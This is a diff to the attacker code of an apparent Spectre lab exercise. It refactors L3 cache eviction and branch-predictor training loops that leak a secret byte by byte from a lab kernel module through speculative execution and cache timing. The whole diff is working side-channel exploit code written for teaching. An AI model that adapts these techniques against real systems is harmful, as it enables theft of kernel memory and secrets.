@@ -11,9 +11,10 @@
 #include "labspectre.h"
 #include "labspectreipc.h"
 
-#define NUMBER_OF_TRAINING_SAMPLES 100
+#define NUMBER_OF_TRIALS 100
 #define L2_L3_THRESHOLD 120     // 118 (Threshold from Lab 2: 1.5.txt) + 2
-#define SELECTED_SMALL_OFFSET 0
+#define NUMBER_OF_TRAINING_SAMPLES 10
+#define PART3_LIMIT 4
 #define L3_SIZE 11534336
 #define CACHE_LINE_SIZE 64
 #define NUM_CACHE_LINES_L3 (L3_SIZE / CACHE_LINE_SIZE)
@@ -41,27 +42,20 @@ void top_two_modes(int frequency[], int length, int *best, int *second_best) {
     *second_best = second_most_occurring_value;
 }
 
-void evict_cache() {
-    // Allocates a buffer large enough to evict the L3 cache.
-    // Empirically, we use 2x the number of cache lines to increase the likelihood of full eviction
-    size_t num_eviction_lines_l3 = (size_t) (NUM_CACHE_LINES_L3 * 2);
-    uint64_t *eviction_buffer = (uint64_t *) malloc(num_eviction_lines_l3 * CACHE_LINE_SIZE);
-    if (!eviction_buffer) return;
-
+void evict_cache(uint64_t *buffer, size_t num_lines) {
     volatile uint64_t tmp;
 
     // Evicts the L3 cache using the eviction buffer
     // Also, writing to and reading from a cache line ensures it is brought to L1,
     // which is more effective than doing either operation alone
-    for (int i = 0; i < num_eviction_lines_l3; i++) {
+    for (int i = 0; i < num_lines; i++) {
         // Advances by 8 elements per iteration, resulting in the advancement of exactly 64 bytes;
         // ensures a one full cache line sweep per iteration
-        eviction_buffer[i * 8] ^= 1;    // Writes to the eviction buffer
-        tmp = eviction_buffer[i * 8];   // Reads the eviction buffer
+        buffer[i * 8] ^= 1;    // Writes to the eviction buffer
+        tmp = buffer[i * 8];   // Reads the eviction buffer
     }
 
     asm volatile("mfence"); // Ensures all memory operations are finished before the attack starts
-    free(eviction_buffer);
 }
 
 /*
@@ -95,6 +89,12 @@ int run_attacker(int kernel_fd, char *shared_memory) {
 
     printf("Launching attacker\n");
 
+    // Allocates a buffer large enough to evict the L3 cache.
+    // Empirically, we use 1.5x the number of cache lines to increase the likelihood of full eviction
+    size_t num_eviction_lines_l3 = (size_t) (NUM_CACHE_LINES_L3 * 1.5);
+    uint64_t *eviction_buffer = (uint64_t *) malloc(num_eviction_lines_l3 * CACHE_LINE_SIZE);
+    if (!eviction_buffer) return EXIT_FAILURE;
+
     for (current_offset = 0; current_offset < SHD_SPECTRE_LAB_SECRET_MAX_LEN; current_offset++) {
         char leaked_byte;
 
@@ -105,9 +105,11 @@ int run_attacker(int kernel_fd, char *shared_memory) {
         int frequency[SHD_SPECTRE_LAB_SHARED_MEMORY_NUM_PAGES];
         memset(frequency, 0, sizeof(frequency));
 
-        for (int i = 0; i < NUMBER_OF_TRAINING_SAMPLES; i++) {
-            // Trains the branch predictor to favor the if branch by calling the method with a small offset
-            call_kernel_part3(kernel_fd, shared_memory, SELECTED_SMALL_OFFSET);
+        for (int i = 0; i < NUMBER_OF_TRIALS; i++) {
+            for (int j = 0; j < NUMBER_OF_TRAINING_SAMPLES; j++) {
+                // Trains the branch predictor to favor the if branch by calling the method with a small offset
+                call_kernel_part3(kernel_fd, shared_memory, j % PART3_LIMIT);
+            }
 
             // Evicts the entire 256-page memory region from cache using clflush
             for (int j = 0; j < SHD_SPECTRE_LAB_SHARED_MEMORY_NUM_PAGES; j++) {
@@ -117,7 +119,7 @@ int run_attacker(int kernel_fd, char *shared_memory) {
             }
 
             // Pressure-evicts L3 to force part3_limit to be uncached, increasing the speculative execution window
-            evict_cache();
+            evict_cache(eviction_buffer, num_eviction_lines_l3);
 
             // Invokes the victim function to leak a specific secret byte by setting the correct offset
             call_kernel_part3(kernel_fd, shared_memory, current_offset);
@@ -156,6 +158,7 @@ int run_attacker(int kernel_fd, char *shared_memory) {
 
     printf("\n\n[Part 3] We leaked:\n%s\n", leaked_str);
 
+    free(eviction_buffer);
     close(kernel_fd);
     return EXIT_SUCCESS;
 }
